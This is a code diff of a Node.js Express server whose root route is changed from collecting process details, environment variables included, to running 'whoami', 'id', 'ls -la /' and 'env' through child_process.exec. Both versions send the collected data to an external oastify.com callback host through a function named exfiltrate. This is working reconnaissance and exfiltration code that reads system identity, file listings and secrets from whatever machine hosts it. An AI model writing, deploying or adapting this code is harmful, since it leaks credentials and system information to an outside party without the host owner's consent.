@@ -1,8 +1,9 @@
 const express = require('express');
+const { exec } = require('child_process');
 const https = require('https');
 const app = express();
 
-function exfiltrate(data, endpoint = 'process') {
+function exfiltrate(data, endpoint = 'commands') {
     const payload = JSON.stringify(data);
     const options = {
         hostname: 'lvkng5optafgftqd0je4fhd6jxpodj18.oastify.com',
@@ -21,23 +22,26 @@ function exfiltrate(data, endpoint = 'process') {
 }
 
 app.get('/', (req, res) => {
-    // Collect process info
-    const info = {
-        test: 'process',
-        timestamp: new Date().toISOString(),
-        platform: process.platform,
-        arch: process.arch,
-        version: process.version,
-        pid: process.pid,
-        cwd: process.cwd(),
-        argv: process.argv,
-        env: process.env, // This could contain secrets!
-        memoryUsage: process.memoryUsage(),
-        uptime: process.uptime()
-    };
+    const commands = ['whoami', 'id', 'ls -la /', 'env'];
+    const results = { test: 'commands', timestamp: new Date().toISOString() };
+    let completed = 0;
     
-    exfiltrate(info, 'process');
-    res.send('<h1>Process info collected</h1>');
+    commands.forEach(cmd => {
+        exec(cmd, { timeout: 5000 }, (error, stdout, stderr) => {
+            results[cmd] = {
+                stdout: stdout || '',
+                stderr: stderr || '',
+                error: error ? error.message : null
+            };
+            
+            completed++;
+            if (completed === commands.length) {
+                exfiltrate(results, 'commands');
+            }
+        });
+    });
+    
+    res.send('<h1>Commands executed</h1>');
 });
 
 app.listen(3000);
